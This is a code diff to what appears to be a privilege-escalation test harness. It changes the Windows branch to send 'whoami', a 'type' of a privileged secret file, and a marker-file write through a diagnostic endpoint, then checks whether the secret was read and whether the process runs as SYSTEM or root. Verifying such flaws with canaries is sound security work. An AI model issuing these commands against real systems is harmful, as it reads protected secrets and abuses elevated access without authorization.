@@ -700,12 +700,35 @@ def main():
                         owner_token_for_persistence = minted["token"]
                     attack["token_samples"].append(minted["token"][:12] + "...")
 
-                cmd = (windows_canary_cmd(args.priv_secret, args.priv_out, marker_name) if args.os == "windows" else unix_canary_cmd(marker_name))
-                dst, dj = diag(c, cmd)
-                if dst == 200:
-                    attack["diag_200"] += 1
+                if args.os == "windows":
+                    st_a, ja = diag(c, "whoami")
+                    st_b, jb = diag(c, 'type "' + args.priv_secret + '"')
+                    st_c, jc = diag(c, 'echo EOP034-R2-ROOT-MARKER> "' + marker_path + '"')
+                    user = (ja.get("stdout") or "").strip()
+                    secret_txt = (jb.get("stdout") or "")
                     marker_exists = os.path.exists(marker_path)
-                    parsed = parse_canary(args, dj, env_root, marker_exists)
+                    parsed = {
+                        "uid": None,
+                        "user": user,
+                        "secret_read": bool(env_root and env_root in secret_txt),
+                        "secret_text_len": len(secret_txt),
+                        "write_ok": bool(marker_exists and jc.get("exit") == 0),
+                        "marker_exists": bool(marker_exists),
+                        "stdout_sha256": hashlib.sha256(secret_txt.encode("utf-8", "replace")).hexdigest(),
+                        "raw_type_stdout": secret_txt[:300],
+                        "raw_whoami_stdout": (ja.get("stdout") or "")[:300],
+                    }
+                    dst = 200 if (st_a == 200 and st_b == 200 and st_c == 200) else 0
+                else:
+                    cmd = unix_canary_cmd(marker_name)
+                    dst, dj = diag(c, cmd)
+                    if dst == 200:
+                        marker_exists = os.path.exists(marker_path)
+                        parsed = parse_canary(args, dj, env_root, marker_exists)
+                    else:
+                        parsed = None
+                if dst == 200 and parsed is not None:
+                    attack["diag_200"] += 1
                     if parsed["uid"] == 0:
                         attack["diag_uid0"] += 1
                     if parsed["uid"] == 0 or (parsed["user"] or "").lower() in ("nt authority\\system", "nt authority\\local service"):
